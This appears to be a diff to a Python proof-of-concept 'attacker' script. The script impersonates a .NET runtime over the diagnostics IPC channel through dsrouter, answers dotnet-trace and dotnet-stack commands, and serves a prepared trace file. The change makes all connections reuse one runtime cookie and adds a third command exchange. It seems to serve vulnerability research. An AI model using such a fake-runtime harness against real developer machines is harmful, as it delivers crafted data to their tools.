@@ -101,8 +101,14 @@ def main():
         trace = fh.read()
     print("ATTACKER mode=serve trace=%s bytes=%d" % (trace_path, len(trace)), flush=True)
 
+    # A real runtime reconnects with the SAME runtime cookie for each tool IPC
+    # connection. The dsrouter's NetServerRouterFactory keeps one endpoint and
+    # waits for new streams on that cookie, so every attacker connection must
+    # reuse it.
+    cookie = 0x41
+
     # First pairing: the developer tool's EventPipe start command.
-    s1 = advertise(port, cookie_byte=0x41)
+    s1 = advertise(port, cookie_byte=cookie)
     print("ADVERTISED1", flush=True)
     cmd1, payload1, hdr1 = read_command(s1)
     print("CMD1 cmd=%r payload=%d" % (cmd1, len(payload1)), flush=True)
@@ -117,19 +123,40 @@ def main():
         s1.sendall(ok_response())
         print("SENT_OK_NONSTART", flush=True)
 
-    # Second pairing: the tool's StopTracing command uses a new IPC connection.
-    s2 = advertise(port, cookie_byte=0x42)
+    # The tool opens a new IPC connection for each later command. dotnet-trace
+    # defaults --resume-runtime:true, so the next command is Process/ResumeRuntime
+    # (0x04/0x01); dotnet-stack goes straight to EventPipe/StopTracing (0x02/0x01).
+    s2 = advertise(port, cookie_byte=cookie)
     print("ADVERTISED2", flush=True)
     cmd2, payload2, hdr2 = read_command(s2, timeout=25.0)
     print("CMD2 cmd=%r payload=%d" % (cmd2, len(payload2)), flush=True)
     if cmd2 is not None:
         s2.sendall(ok_response())
-        print("SENT_STOP_OK", flush=True)
-    time.sleep(0.5)
-    try:
-        s2.close()
-    except Exception:
-        pass
+        print("SENT_OK2", flush=True)
+    if cmd2 is not None and cmd2[0] == 0x04 and cmd2[1] == 0x01:
+        time.sleep(0.1)
+        try:
+            s2.close()
+        except Exception:
+            pass
+        s3 = advertise(port, cookie_byte=cookie)
+        print("ADVERTISED3", flush=True)
+        cmd3, payload3, hdr3 = read_command(s3, timeout=25.0)
+        print("CMD3 cmd=%r payload=%d" % (cmd3, len(payload3)), flush=True)
+        if cmd3 is not None:
+            s3.sendall(ok_response())
+            print("SENT_STOP_OK", flush=True)
+        time.sleep(0.5)
+        try:
+            s3.close()
+        except Exception:
+            pass
+    else:
+        time.sleep(0.5)
+        try:
+            s2.close()
+        except Exception:
+            pass
     try:
         s1.close()
     except Exception:
